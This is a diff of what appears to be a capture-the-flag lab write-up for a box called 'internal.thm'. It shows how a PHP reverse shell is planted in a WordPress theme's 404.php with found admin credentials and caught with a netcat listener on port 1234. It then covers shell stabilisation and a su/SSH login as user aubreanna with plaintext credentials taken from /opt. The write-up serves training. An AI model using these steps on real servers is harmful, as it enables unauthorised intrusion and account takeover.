@@ -147,106 +147,119 @@ http://1internal.thm/blog/wp-admin
 
 ![WordPress Login Page](./PoC/Screenshot_24.png)
 
-*Figure X: Accessing `http://internal.thm` in the browser confirms an exposed WordPress administrative login portal.*
+*Figure 2.3: Accessing `http://internal.thm` in the browser confirms an exposed WordPress administrative login portal.*
 
 
 
+## 💥3. Exploitation: Reverse Shell via WordPress Theme Editor
 
-
-### Exploitation: Reverse Shell via WordPress Theme Editor
-
-After Admin page Login
+**Target IP / Hostname:** `10.49.171.185` (`internal.thm`)  
 **Target URL:** `http://internal.thm`  
 **Modified File:** `404.php` (`Twenty Seventeen` Theme)  
+**Attacker Listener:** `192.168.128.231:1234`  
+**Compromised Context:** `uid=33(www-data) gid=33(www-data) groups=33(www-data)`  
 
-#### Steps to Reproduce:
+### Steps to Reproduce
 
-```bash
-1. From the authenticated WordPress Admin Dashboard, navigate to **Appearance** > **Theme Editor** in the left-hand menu.
+#### 1. Inject PHP Reverse Shell Payload
+1. After authenticating to the WordPress Admin Dashboard (`admin` / `my2boys`), navigate to **Appearance** > **Theme Editor** in the left-hand menu.
 2. Confirm that the active theme (**Twenty Seventeen**) is selected in the top-right dropdown menu.
-3. Under the **Theme Files** sidebar on the right, select **404 Template (`404.php`)** to open it in the code editor.
-4. Replace the default PHP code inside `404.php` with a PHP reverse shell script (configured with the attacker's listener IP and port) and click **Update File** to save the payload.
-5. Start a Netcat listener on the attacking machine (`nc -lvnp <PORT>`) and trigger the payload by browsing to `http://internal.thm` (or any non-existent URL under `/blog/`).
-```
+3. Under the **Theme Files** sidebar on the right, select **404 Template (`404.php`)** to open it in the editor.
+4. Replace the default contents of `404.php` with a PHP reverse shell script (`shell.php`) configured with the attacker's IP (`192.168.128.231`) and port (`1234`), then click **Update File**.
 
-#### Impact:
-`Unrestricted file editing privileges within the WordPress administrative panel allow an attacker to execute arbitrary PHP code on the underlying server, resulting in a reverse shell connection as the web server user (`www-data`).`
-
-
- Start a Netcat listener on the attacking machine
-
-```bash
-nc -lvnp 1234
-```
-
-Trigger the payload by visiting the modified template URL directly
-
-```bash
-http://internal.thm/blog/wp-content/themes/twentyseventeen/404.php
-```
-
- Shell access was obtained as `www-data`, and the shell was stabilized using Python:
-
-
-Once the reverse shell connects as `www-data`, stabilize the interactive TTY shell using Python
-
-```bash
-python3 -c 'import pty; pty.spawn("/bin/bash")'
-```
-
----
 
 #### 📸 Proof of Concept (PoC):
 
-![Figure X: Successful WordPress Administrative Login & Email Verification Bypass](./PoC/Screenshot_25.png)
 
-*Figure X: Successful administrative authentication on `internal.thm/blog/` displaying the post-login email verification prompt.*
+![WordPress Administration Email Verification Bypass](./PoC/Screenshot_25.pn)
 
+*Figure X: Successful WordPress administrative login showing the administration email verification prompt with the "Remind me later" option highlighted.*
 
 ![Figure X: Injecting PHP Reverse Shell Payload into WordPress 404.php Template](./PoC/Screenshot_8.png)
 
 *Figure X: Modifying the `404.php` template within the WordPress Theme Editor to inject a PHP reverse shell payload.*
 
 
+#### 2. Start Netcat Listener
+Start a Netcat listener on the attacking machine to catch the incoming callback:
+
+```bash
+nc -lvnp 1234
+```
+
+#### 3. Trigger the Payload
+
+Trigger the modified template by browsing directly to the `404.php` URL (or any non-existent path under `/blog/`):
+
+```text
+http://internal.thm/blog/wp-content/themes/twentyseventeen/404.php
+```
+
+#### 📸 Proof of Concept (PoC):
+
+![Figure Y: Reverse Shell Connection Established as www-data on Port 1234](./PoC/Screenshot_9.png)
+
+*Figure Y: Netcat listener receiving the reverse shell callback from `10.49.171.185` and confirming command execution as `www-data@internal`.*
 
 
+#### 4. Stabilize the Interactive Shell
+Once the reverse shell connects as `www-data`, spawn a fully interactive TTY bash shell using Python:
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
 
-## 🔄 3. Lateral Movement (`www-data` ➔ `aubreanna`)
+### Impact
+Unrestricted file editing privileges within the WordPress administrative panel allow an attacker to execute arbitrary PHP code on the underlying Linux server (`Linux internal 4.15.0-112-generic`), granting initial foothold access as the `www-data` service account.
 
-During manual filesystem enumeration, a leftover text file was found inside `/opt`:
 
+## 🔄 4. Lateral Movement (`www-data` → `aubreanna`)
+
+During manual post-exploitation filesystem enumeration, a leftover plaintext credential file (`wp-save.txt`) was discovered inside `/opt`.
+
+* **Sensitive File:** `/opt/wp-save.txt`
 * **Discovered Credentials:** `aubreanna : bubb13guM!@#123`
 
+### Steps to Reproduce
+
+#### 1. Enumerate `/opt` and Extract Credentials
+Inspect the `/opt` directory and read the contents of `wp-save.txt`:
 ```bash
 cd /opt
 ls -la
 cat wp-save.txt
 ```
-```bash
-su aubreanna
-Password:
-```
-```bash
-cd /home
-ls -la
-cd aubreanna
-ls -la
-cat user.txt
-```
-Use SSH
-```bash
-ssh aubreanna@internal.thm
-Password:
-cd /home
-ls -la
-cat user.txt
-```
 
-* **User Flag:** `THM{int3rna1********}`
+#### 2. Switch User & Retrieve `user.txt`
+Authenticate as `aubreanna` via `su` (or connect directly over SSH for a fully interactive session):
 
-Using these credentials, an SSH session was established as `aubreanna`, granting access to the first flag:
+* **Option A: Switch User (`su`)**
+  ```bash
+  su aubreanna
+  # Password: bubb13guM!@#123
+
+  cd /home/aubreanna
+  ls -la
+  cat user.txt
+  ```
+
+* **Option B: Direct SSH Access**
+  ```bash
+  ssh aubreanna@internal.thm
+  # Password: bubb13guM!@#123
+
+  cd /home/aubreanna
+  ls -la
+  cat user.txt
+  ```
 
 
+
+#### 📸 Proof of Concept (PoC):
+
+
+![Figure X: Lateral Movement to aubreanna and User Flag Retrieval](./PoC/Screenshot_10.png)
+
+*Figure X: Reading plaintext credentials from `/opt/wp-save.txt`, authenticating as `aubreanna`, and capturing `user.txt`.*
 
 
 
